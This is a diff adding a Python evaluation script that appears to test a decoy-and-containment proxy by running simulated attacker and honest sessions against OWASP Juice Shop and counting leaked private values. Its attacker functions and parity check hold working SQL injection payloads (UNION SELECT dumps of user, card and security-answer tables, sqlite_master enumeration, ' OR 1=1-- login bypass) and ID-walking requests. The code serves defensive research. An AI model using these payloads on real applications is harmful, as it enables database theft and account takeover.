@@ -1,0 +1,307 @@
+"""
+What does an attacker take from a second application? (semester 8, docs/SEM8_PLAN.md)
+
+The same question as tools/containment_eval.py, asked of OWASP Juice Shop, with the
+semester 7 meter exactly as it was frozen: it has never seen this application. Leaks are
+counted at the attacker's end, and injections in the real application's own access log.
+
+    no_decoy        the semester 7 setup for this application: scored, never diverted
+    forward_first   + the generated twin, moved to on the request AFTER the decision
+    contain         + the deciding request itself is contained
+    adapted         + the login is described to the meter (adf/proxy/dialect.py)
+
+No bait is shown: the baits were written for the portal and certified there.
+
+    python -m tools.twin_eval --sessions 48
+
+The traffic was written before any result was seen, and includes cases the system should
+find hard: honest searches with an apostrophe, and attackers who never send a payload.
+"""
+
+from __future__ import annotations
+
+import argparse
+import json
+import random
+import re
+import sqlite3
+import statistics
+import tempfile
+import time
+from pathlib import Path
+
+import httpx
+
+from adf.decoy.twin import private_values, public_text
+from tools.stats_report import wilson
+from tools.twin_stack import _docker, proxy_env, start_proxy, two_copies
+
+_AS_FROZEN = {"ADF_APPLICATION__LOGIN_PATH": ""}
+ARMS = {
+    "no_decoy": {"ADF_MODE": "b2_passive", **_AS_FROZEN},
+    "forward_first": {"ADF_CONTAINMENT__SCORE_BEFORE_FORWARD": "false",
+                      "ADF_CONTAINMENT__WITHHOLD_RESPONSE": "false", **_AS_FROZEN},
+    "contain": _AS_FROZEN,
+    "adapted": {},
+}
+SEARCH = "/rest/products/search"
+#: Demo accounts Juice Shop documents publicly. Attack and honest sessions use different
+#: ones, because a signed token for one account in one second is the same token.
+ATTACKER = ("jim@juice-sh.op", "ncc-1701", 2)
+HONEST = ("bender@juice-sh.op", "OhG0dPlease1nsertLiquor!", 3)
+
+
+_LAST_LOGIN: dict[str, int] = {}
+
+
+class Visitor:
+    def __init__(self, base: str, facts: dict[str, str], own: set[str]) -> None:
+        self.http = httpx.Client(base_url=base, timeout=20, trust_env=False)
+        self.pattern = re.compile("|".join(re.escape(f) for f in sorted(facts, key=len, reverse=True)))
+        self.own, self.shown = own, []
+
+    def __call__(self, method: str, path: str, **kw) -> httpx.Response:
+        r = self.http.request(method, path, **kw)
+        self.shown.append({"facts": set(self.pattern.findall(r.text)) - self.own,
+                           "ms": r.elapsed.total_seconds() * 1000, "status": r.status_code})
+        return r
+
+    def login(self, email: str, password: str) -> bool:
+        # One account signing in twice within a second gets the same signed token both
+        # times, and the proxy then rightly takes the two for one visitor. Real people do
+        # not do that; a fast script does, and it would blur the sessions being counted.
+        account = email if "'" not in email else "injected"
+        while int(time.time()) == _LAST_LOGIN.get(account):
+            time.sleep(0.02)
+        r = self("POST", "/rest/user/login", json={"email": email, "password": password})
+        if r.status_code != 200:
+            return False
+        _LAST_LOGIN[account] = int(time.time())
+        token = r.json()["authentication"]["token"]
+        self.http.headers["Authorization"] = f"Bearer {token}"
+        self.http.cookies.set("token", token)
+        return True
+
+
+# -- attackers ---------------------------------------------------------------
+
+def _union(table: str, columns: str, rng: random.Random) -> str:
+    end = rng.choice(["--", "-- ", "/*"])
+    cols = (columns.split(",") + [str(i) for i in range(1, 10)])[:9]
+    return f"{rng.choice(['zz', 'qwert', ''])}')) UNION SELECT {','.join(cols)} FROM {table}{end}"
+
+
+def union_dump(v: Visitor, rng: random.Random) -> None:
+    v("GET", SEARCH, params={"q": rng.choice(["apple", "juice", "banana"])})
+    v("GET", SEARCH, params={"q": "'"})
+    v("GET", SEARCH, params={"q": "'))--"})
+    for table, cols in rng.sample([("Users", "id,email,password,role"), ("Cards", "id,fullName,cardNum,expYear"),
+                                   ("SecurityAnswers", "id,answer,UserId"), ("Addresses", "id,fullName,streetAddress,mobileNum")], 3):
+        v("GET", SEARCH, params={"q": _union(table, cols, rng)})
+
+
+def one_shot(v: Visitor, rng: random.Random) -> None:
+    """Knows the application already: the very first request is the dump."""
+    v("GET", SEARCH, params={"q": _union("Users", "id,email,password,role", rng)})
+    v("GET", SEARCH, params={"q": _union("Cards", "id,fullName,cardNum,expYear", rng)})
+
+
+def login_bypass(v: Visitor, rng: random.Random) -> None:
+    v("GET", SEARCH, params={"q": ""})
+    if v.login(rng.choice(["' OR 1=1--", "admin@juice-sh.op'--", "' OR true--"]), "x"):
+        for path in ("/api/Users", "/rest/user/authentication-details", "/api/Complaints"):
+            v("GET", path)
+
+
+def basket_walk(v: Visitor, rng: random.Random) -> None:
+    """No payload at all: only other people's ids."""
+    v.login(*ATTACKER[:2])
+    for i in rng.sample(range(1, 6), 5):
+        v("GET", f"/rest/basket/{i}")
+    v("GET", "/api/Users")
+
+
+def quiet_reader(v: Visitor, rng: random.Random) -> None:
+    """Calls a public endpoint that happens to include password hashes."""
+    v("GET", SEARCH, params={"q": rng.choice(["lemon", "juice"])})
+    v("GET", "/rest/memories")
+
+
+# -- honest visitors ---------------------------------------------------------
+
+def browse(v: Visitor, rng: random.Random) -> None:
+    for q in ("", *rng.sample(["apple", "juice", "green smoothie", "t-shirt", "sticker", "owasp"], 3)):
+        v("GET", SEARCH, params={"q": q})
+    for i in rng.sample(range(1, 20), 3):
+        v("GET", f"/rest/products/{i}/reviews")
+
+
+def shop(v: Visitor, rng: random.Random) -> None:
+    v.login(*HONEST[:2])
+    v("GET", "/rest/user/whoami")
+    v("GET", f"/rest/basket/{HONEST[2]}")
+    v("GET", SEARCH, params={"q": rng.choice(["apple", "melon", "banana"])})
+    v("GET", "/api/Cards")
+    v("GET", "/api/Addresss")
+
+
+def apostrophe(v: Visitor, rng: random.Random) -> None:
+    v("GET", SEARCH, params={"q": rng.choice(["o'saft", "d'or", "kid's juice", "world's best"])})
+    v("GET", SEARCH, params={"q": rng.choice(["orange", "best"])})
+    v("GET", "/rest/products/1/reviews")
+
+
+def mistyped(v: Visitor, rng: random.Random) -> None:
+    v.login(HONEST[0], "wrong-one")
+    v.login(HONEST[0], "wrong-two")
+    shop(v, rng)
+
+
+ATTACKS = {f.__name__: f for f in (union_dump, one_shot, login_bypass, basket_walk, quiet_reader)}
+BENIGN = {f.__name__: f for f in (browse, shop, apostrophe, mistyped)}
+
+
+# -- measuring ---------------------------------------------------------------
+
+def facts_of(folder: Path, plan) -> tuple[dict[str, str], dict[int, set[str]]]:
+    conn = sqlite3.connect(folder / "source.sqlite")
+    try:
+        public = public_text(conn, plan)
+        facts = {v: w for v, w in private_values(conn, plan).items() if v not in public}
+        own = {}
+        for uid in (ATTACKER[2], HONEST[2]):
+            own[uid] = {str(v) for t, c in (("Users", "id"), ("Addresses", "UserId"), ("Cards", "UserId"),
+                                            ("SecurityAnswers", "UserId"))
+                        for row in conn.execute(f'SELECT * FROM {t} WHERE "{c}" = ?', (uid,)) for v in row}
+        return facts, own
+    finally:
+        conn.close()
+
+
+def injections_seen(container: str) -> int:
+    """From the real application's own log, not from the proxy under test."""
+    with tempfile.TemporaryDirectory() as d:
+        _docker("cp", f"{container}:/juice-shop/logs", d)
+        text = "".join(f.read_text("utf-8", "replace") for f in Path(d).rglob("access.log*"))
+    return len(re.findall(r"UNION(?:%20|\+)SELECT", text, re.I))
+
+
+def _shape(value):
+    """What a page looks like with its data removed."""
+    if isinstance(value, dict):
+        return {k: _shape(v) for k, v in sorted(value.items())}
+    if isinstance(value, list):
+        return [len(value), _shape(value[0]) if value else None]
+    return type(value).__name__
+
+
+def parity(app_port: int) -> dict:
+    """The same requests to both copies directly: does anything but the data differ?"""
+    who, answers, ms = [], [], ([], [])
+    for i in range(2):
+        v = httpx.Client(base_url=f"http://127.0.0.1:{app_port + i}", timeout=20, trust_env=False)
+        token = v.post("/rest/user/login", json={"email": "' OR 1=1--", "password": "x"}).json()["authentication"]["token"]
+        v.headers["Authorization"] = f"Bearer {token}"
+        who.append(v)
+    payloads = ["", "apple", "'", "'))--", "')) ORDER BY 9--", "')) ORDER BY 10--", "')) UNION SELECT 1--",
+                "zz')) UNION SELECT sql,2,3,4,5,6,7,8,9 FROM sqlite_master--",
+                "zz')) UNION SELECT sqlite_version(),2,3,4,5,6,7,8,9--",
+                *(f"zz')) UNION SELECT id,2,3,4,5,6,7,8,9 FROM {t}--"
+                  for t in ("Users", "Cards", "Addresses", "SecurityAnswers", "Feedbacks", "nosuchtable"))]
+    paths = [(SEARCH, {"q": q}) for q in payloads] + [(p, None) for p in (
+        "/api/Users", "/api/Feedbacks", "/api/Complaints", "/api/Users/1", "/api/Users/99", "/rest/basket/1",
+        "/rest/basket/99", "/rest/memories", "/rest/user/whoami", "/rest/user/authentication-details",
+        "/rest/products/1/reviews", "/api/Products/1", "/ftp", "/nosuchpage", "/rest/nosuchpage")]
+    for path, params in paths:
+        pair = []
+        for i, v in enumerate(who):
+            r = v.get(path, params=params)
+            body = _shape(r.json()) if "json" in r.headers.get("content-type", "") else None
+            pair.append((r.status_code, r.headers.get("content-type"), sorted(r.headers), body))
+            ms[i].extend(v.get(path, params=params).elapsed.total_seconds() * 1000 for _ in range(5))
+        answers.append((path, params, pair[0] == pair[1]))
+    return {"requests": len(answers), "same_status_headers_and_structure": sum(a[2] for a in answers),
+            "different": [a[:2] for a in answers if not a[2]],
+            "median_ms_real": round(statistics.median(ms[0]), 2), "median_ms_twin": round(statistics.median(ms[1]), 2)}
+
+
+def run_arm(arm: str, folder: Path, names, plan, sessions: int, seed: int, app_port: int, port: int) -> dict:
+    facts, own = facts_of(folder, plan)
+    rows, before_count = [], injections_seen(names[0])
+    with tempfile.TemporaryDirectory() as logs:
+        env = proxy_env(folder, app_port, port, ADF_LOGGING__LOG_DIR=logs, ADF_LOGGING__LABEL_DIR=logs,
+                        ADF_BAIT__HOLDOUT_FRACTION="0", **ARMS[arm])
+        proxy = start_proxy(env)
+        try:
+            for stream, kinds in (("attack", ATTACKS), ("benign", BENIGN)):
+                for i in range(sessions):
+                    kind = list(kinds)[i % len(kinds)]
+                    who = Visitor(f"http://127.0.0.1:{port}", facts,
+                                  own[ATTACKER[2] if stream == "attack" else HONEST[2]])
+                    who("GET", "/rest/admin/application-version")
+                    kinds[kind](who, random.Random(f"{seed}:{stream}:{i}"))
+                    rows.append({"arm": arm, "stream": stream, "kind": kind, "shown": who.shown,
+                                 "sid": who.http.cookies.get("adf_sid")})
+                    who.http.close()
+        finally:
+            proxy.terminate()
+            proxy.wait(10)
+        actions: dict[str, list[str]] = {}
+        for f in Path(logs).glob("proxy.*.jsonl"):
+            for line in f.open(encoding="utf-8"):
+                r = json.loads(line)
+                actions.setdefault(r["session"]["session_id"], []).append(r["decision"]["action"])
+    for row in rows:
+        decided = next((i for i, a in enumerate(actions.get(row["sid"], [])) if a == "divert"), None)
+        shown = row.pop("shown")
+        before = set().union(*(s["facts"] for s in shown[:decided]))
+        after = set().union(*(s["facts"] for s in shown[decided:])) - before if decided is not None else set()
+        row |= {"caught": decided is not None, "requests": len(shown), "before": len(before), "after": len(after),
+                "statuses": [s["status"] for s in shown],
+                "decision_ms": shown[decided]["ms"] if decided is not None else None}
+        del row["sid"]
+    return {"rows": rows, "injections_on_real_app": injections_seen(names[0]) - before_count}
+
+
+def summarise(arm: dict) -> dict:
+    att = [r for r in arm["rows"] if r["stream"] == "attack"]
+    ben = [r for r in arm["rows"] if r["stream"] == "benign"]
+    caught = [r for r in att if r["caught"]]
+    leaking = sum(r["after"] > 0 for r in caught)
+    kinds = lambda rows: {k: f"{sum(r['caught'] for r in rows if r['kind'] == k)}/{sum(r['kind'] == k for r in rows)}"
+                          for k in dict.fromkeys(r["kind"] for r in rows)}
+    return {"attack_caught": f"{len(caught)}/{len(att)}", "benign_diverted": f"{sum(r['caught'] for r in ben)}/{len(ben)}",
+            "caught_but_leaked": f"{leaking}/{len(caught)}",
+            "leak_rate_95": [round(x, 3) for x in wilson(leaking, len(caught))] if caught else None,
+            "facts_at_or_after_decision": sum(r["after"] for r in caught),
+            "facts_before_decision": sum(r["before"] for r in caught),
+            "facts_by_attackers_never_caught": sum(r["before"] for r in att if not r["caught"]),
+            "injections_on_real_app": arm["injections_on_real_app"],
+            "attacks_caught_by_kind": kinds(att), "benign_diverted_by_kind": kinds(ben)}
+
+
+def main() -> None:
+    ap = argparse.ArgumentParser(description="Leak evaluation on OWASP Juice Shop.")
+    ap.add_argument("--sessions", type=int, default=40, help="per stream and arm")
+    ap.add_argument("--seed", type=int, default=820_000)
+    ap.add_argument("--port-base", type=int, default=23000)
+    ap.add_argument("--out", default="data/eval/twin_juiceshop_dev.json")
+    args = ap.parse_args()
+    started, result = time.time(), {"sessions_per_stream": args.sessions, "seed": args.seed, "arms": {}}
+    with tempfile.TemporaryDirectory() as d, two_copies(Path(d), args.port_base, name="adf-twineval") as (names, plan):
+        result["parity"] = parity(args.port_base)
+        for i, arm in enumerate(ARMS):
+            done = run_arm(arm, Path(d), names, plan, args.sessions, args.seed, args.port_base, args.port_base + 10 + i)
+            result["arms"][arm] = {"summary": summarise(done), "sessions": done["rows"]}
+    Path(args.out).parent.mkdir(parents=True, exist_ok=True)
+    Path(args.out).write_text(json.dumps(result, indent=1), encoding="utf-8")
+    for arm, r in result["arms"].items():
+        print(f"\n{arm}")
+        for k, v in r["summary"].items():
+            print(f"  {k:34}{v}")
+    print(f"\nreal application against twin, asked directly: {json.dumps(result['parity'])}")
+    print(f"\nwrote {args.out} ({time.time() - started:.0f}s)")
+
+
+if __name__ == "__main__":
+    main()
